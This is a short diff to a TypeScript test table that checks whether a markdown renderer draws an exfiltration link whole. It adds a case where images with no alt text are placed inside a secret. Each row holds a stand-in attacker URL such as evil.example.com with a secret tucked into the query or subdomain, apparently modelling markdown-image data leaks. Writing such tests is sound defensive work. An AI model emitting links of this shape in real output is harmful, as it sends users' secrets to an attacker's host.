@@ -60,6 +60,8 @@ const ROWS: [string, string, string, boolean][] = [
   // An image on a listed host drew no text; and one on each kind of host in one address. Now a
   // listed picture is its words as a link (never loaded), so neither is drawn whole; the stored text still holds both.
   ['an image on a listed host', 'https\\://evil.example.com/?d=SEC![abc](https://docs.example.com/i.png)RET', SECRET, false],
+  // A listed picture with no alt draws its address; an unlisted one draws nothing. One choice for both missed this mix.
+  ['a listed and an unlisted picture with no alt', 'https\\://evil.example.com/?d=SEC![](https://docs.example.com/j.png)![](x)RET', SECRET, false],
   ['a listed and an unlisted image', 'https\\://evil.example.com/?d=S![x](https://docs.example.com/i.png)E![CR](https://u.example.net/i.png)ET', SECRET, false],
   ['a reference link in a bare origin', 'https\\://c2vjcmv0.[ev]il.example.com/ please.\n\n[ev]: x', SUB, true],
   // Round 3 (Sonnet): raw HTML. This renderer shows it as text, so the address is NOT drawn whole; a renderer that
